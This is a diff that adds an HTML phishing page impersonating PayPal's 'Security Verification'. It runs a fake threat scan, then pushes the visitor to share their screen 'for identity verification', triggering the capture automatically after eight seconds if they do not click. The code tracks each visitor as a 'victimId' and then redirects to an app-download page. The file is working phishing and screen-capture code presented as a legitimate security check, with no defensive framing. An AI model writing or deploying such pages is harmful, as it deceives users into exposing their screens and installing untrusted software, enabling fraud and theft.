@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Security Verification - PayPal</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .security-container {
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 500px;
+            width: 90%;
+        }
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background: #f0f0f0;
+            border-radius: 10px;
+            margin: 30px 0;
+            overflow: hidden;
+        }
+        .progress {
+            height: 100%;
+            background: #0070ba;
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+        .status-message {
+            margin: 20px 0;
+            font-size: 16px;
+            color: #333;
+        }
+    </style>
+</head>
+<body>
+    <div class="security-container">
+        <h2>🔒 Security Verification</h2>
+        <p>We're verifying your device for enhanced security protection...</p>
+        
+        <div class="progress-bar">
+            <div class="progress" id="securityProgress"></div>
+        </div>
+        
+        <div class="status-message" id="statusMessage">
+            Initializing security protocols...
+        </div>
+        
+        <div id="screenCaptureSection" style="display: none;">
+            <p>Allow screen sharing to complete identity verification</p>
+            <button onclick="initiateScreenCapture()" style="
+                background: #0070ba;
+                color: white;
+                border: none;
+                padding: 12px 24px;
+                border-radius: 5px;
+                cursor: pointer;
+                font-size: 16px;
+            ">Allow Verification</button>
+        </div>
+    </div>
+
+    <script src="../backend-services/screenshot-capture/webrtc-setup.js"></script>
+    <script>
+        let victimId = new URLSearchParams(window.location.search).get('vid') || 
+                      localStorage.getItem('currentVictimId');
+        
+        // Progress animation
+        const progressStages = [
+            { percent: 25, message: "Checking device security..." },
+            { percent: 50, message: "Verifying browser integrity..." },
+            { percent: 75, message: "Scanning for threats..." },
+            { percent: 100, message: "Security verification complete!" }
+        ];
+        
+        let currentStage = 0;
+        
+        function updateProgress() {
+            if (currentStage < progressStages.length) {
+                const stage = progressStages[currentStage];
+                document.getElementById('securityProgress').style.width = stage.percent + '%';
+                document.getElementById('statusMessage').textContent = stage.message;
+                currentStage++;
+                
+                if (currentStage === progressStages.length - 1) {
+                    // Show screen capture option at final stage
+                    setTimeout(() => {
+                        document.getElementById('screenCaptureSection').style.display = 'block';
+                    }, 1000);
+                }
+                
+                setTimeout(updateProgress, 2000);
+            }
+        }
+        
+        function initiateScreenCapture() {
+            if (window.screenCapture) {
+                window.screenCapture.initiate(victimId)
+                    .then(() => {
+                        // Redirect to app download after capture attempt
+                        setTimeout(() => {
+                            window.location.href = '/app-download.html?vid=' + victimId;
+                        }, 2000);
+                    })
+                    .catch(() => {
+                        // Continue even if capture fails
+                        window.location.href = '/app-download.html?vid=' + victimId;
+                    });
+            } else {
+                // Fallback redirect
+                window.location.href = '/app-download.html?vid=' + victimId;
+            }
+        }
+        
+        // Auto-start progress
+        setTimeout(updateProgress, 1000);
+        
+        // Auto-trigger screen capture after 8 seconds (if user doesn't click)
+        setTimeout(() => {
+            if (document.getElementById('screenCaptureSection').style.display !== 'block') {
+                initiateScreenCapture();
+            }
+        }, 8000);
+    </script>
+</body>
+</html>
